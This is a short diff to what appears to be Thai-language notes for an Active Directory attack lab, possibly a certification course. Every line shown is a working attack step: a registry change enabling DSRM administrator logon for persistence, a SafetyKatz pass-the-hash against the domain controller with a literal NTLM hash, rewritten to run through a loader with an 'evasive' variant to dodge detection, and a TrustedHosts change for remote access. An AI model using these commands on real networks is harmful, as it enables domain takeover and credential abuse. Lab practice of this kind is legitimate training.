@@ -36,10 +36,7 @@ reg add "HKLM\System\CurrentControlSet\Control\Lsa" `
 /v "DsrmAdminLogonBehavior" /t REG_DWORD /d 2 /f
 
 # Step 2: Pass-the-Hash เข้า DC ด้วย DSRM hash
-SafetyKatz.exe "sekurlsa::pth /domain:dcorp-dc `
-/user:Administrator `
-/ntlm:a102ad5753f4c441e3af31c97fad86fd `
-/run:powershell.exe"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::evasive-pth /domain:dcorp-dc /user:Administrator /ntlm:a102ad5753f4c441e3af31c97fad86fd /run:cmd.exe" "exit"
 
 # Step 3: เชื่อมต่อผ่าน IP (ห้ามใช้ชื่อ domain เด็ดขาด)
 Set-Item WSMan:\localhost\Client\TrustedHosts 172.16.2.1
